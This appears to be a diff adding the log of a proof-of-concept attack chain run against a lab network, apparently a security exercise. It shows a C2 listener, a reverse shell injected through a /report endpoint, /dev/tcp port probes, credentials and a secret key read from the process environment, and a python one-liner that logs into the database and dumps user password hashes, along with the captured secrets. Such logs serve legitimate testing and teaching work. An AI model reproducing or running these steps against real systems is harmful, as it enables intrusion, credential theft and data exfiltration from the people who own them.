@@ -1,0 +1,32 @@
+# APT kill-chain PoC  2026-12-31T01:05:02.475665+00:00
+[01:05:02] C2 listener on 0.0.0.0:443, waiting for api-01 to call back...
+[01:05:03] STAGE 1  initial access: logged in as 'bob' (reused credential) -> session=eyJ1c2VyIjoiYm9iIn0.azWqPw.zI76-COGdJiWi2hnggQBYKNHS_c
+[01:05:03] STAGE 2  injecting reverse shell via /report  (sensor=<91 bytes>)
+[01:05:03] C2  reverse shell connected from 10.10.3.21:49980
+[01:05:03] STAGE 2  /report returned; shell should be dialing back
+[01:05:03] STAGE 3  discovery (foothold identity + blocked recon)
+    $ id; hostname; echo cwd=$PWD
+      uid=999(ssle) gid=999(ssle) groups=999(ssle)
+      api-01
+      cwd=/opt/ssle-api
+    $ timeout 3 bash -c 'echo > /dev/tcp/10.10.0.10/22' 2>&1; echo 'probe 10.10.0.10:22 rc='$? '(124=dropped by firewall)'
+      probe 10.10.0.10:22 rc=124 (124=dropped by firewall)
+    $ timeout 3 bash -c 'echo > /dev/tcp/10.10.0.20/22' 2>&1; echo 'probe 10.10.0.20:22 rc='$? '(124=dropped by firewall)'
+      probe 10.10.0.20:22 rc=124 (124=dropped by firewall)
+[01:05:09] STAGE 4  credential access (read DB_PASSWORD from the process env)
+    $ cat /proc/self/environ | tr '\0' '\n' | grep -E 'DB_|SECRET'
+      DB_PASSWORD=1caf57cd42accb4e63d41af381ae9a55
+      DB_USER=api
+      SECRET_KEY=f84f2a2a7a4122b0966f7d05ee69683e34813c5534f5e8da318eb63e440e5f2a
+      DB_HOST=db-01.opo.pt.ssle
+      DB_NAME=ssle
+[01:05:09] STAGE 4  captured DB_PASSWORD = 1caf57cd42accb4e63d41af381ae9a55
+[01:05:09] STAGE 4  captured SECRET_KEY  = f84f2a2a7a4122b0966f7d05ee69683e34813c5534f5e8da318eb63e440e5f2a
+[01:05:09] STAGE 5  collection/exfil (api-01 -> db-01, dump users + readings)
+    $ python3 -c "import psycopg2;c=psycopg2.connect(host='db-01.opo.pt.ssle',dbname='ssle',user='api',password='1caf57cd42accb4e63d41af381ae9a55');cur=c.cursor();cur.execute('select current_user, inet_server_addr()');print('connected as',cur.fetchone());cur.execute('select username,left(password_hash,30)||chr(8230) from users order by username');[print(' ',r[0],r[1]) for r in cur.fetchall()];cur.execute('select count(*) from readings');print('readings rows:',cur.fetchone()[0])"
+      connected as ('api', '10.10.3.41')
+        alice pbkdf2:sha256:260000$kk7gZXFRc…
+        bob pbkdf2:sha256:260000$ib621dHlE…
+        carol pbkdf2:sha256:260000$pBwP9bBAk…
+      readings rows: 0
+[01:05:10] chain complete
